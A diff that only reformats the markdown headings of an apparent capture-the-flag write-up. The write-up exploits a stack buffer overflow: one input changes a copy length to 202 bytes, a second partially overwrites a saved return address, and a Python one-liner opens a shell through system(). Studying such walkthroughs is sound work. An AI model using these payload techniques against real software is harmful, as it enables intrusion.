@@ -237,13 +237,13 @@ Although the destination buffer is only 140 bytes long, 202 bytes are copied int
 
 This allows us to overwrite the saved RBP and the saved return address of handle_msg().
 
-#Exploit development
+# Exploit development
 
-##Desing Payload
+## Desing Payload
 
 The exploit consists of two separate inputs.
 
-###First input – manipulate the copy length
+### First input – manipulate the copy length
 
 ```bash
 input1 = "\xff" * 40 + "\xca"
@@ -253,7 +253,7 @@ The first 40 bytes fill the area between the beginning of the username field and
 
 The final byte overwrites the least significant byte of the original length value (0x8c), changing it to 0xca (202 bytes).
 
-###Second input – overwrite the return address
+### Second input – overwrite the return address
 
 ```bash
 input2 = "\xff" * 200 + target
@@ -277,7 +277,7 @@ target = struct.pack("<I", 0x488c)
 
 Since strncpy() copies exactly 202 bytes, only the first two bytes (8c 48) of this value are actually copied.
 
-#Final exploit
+# Final exploit
 
 ```bash
 (python -c 'import struct, sys, time; \
@@ -295,7 +295,7 @@ The two inputs are sent sequentially, with a short delay between them to allow t
 
 The final cat keeps standard input open and allows us to interact with the shell spawned by system().
 
-#Exploitation result
+# Exploitation result
 
 After the overflow, handle_msg() reaches its epilogue:
 
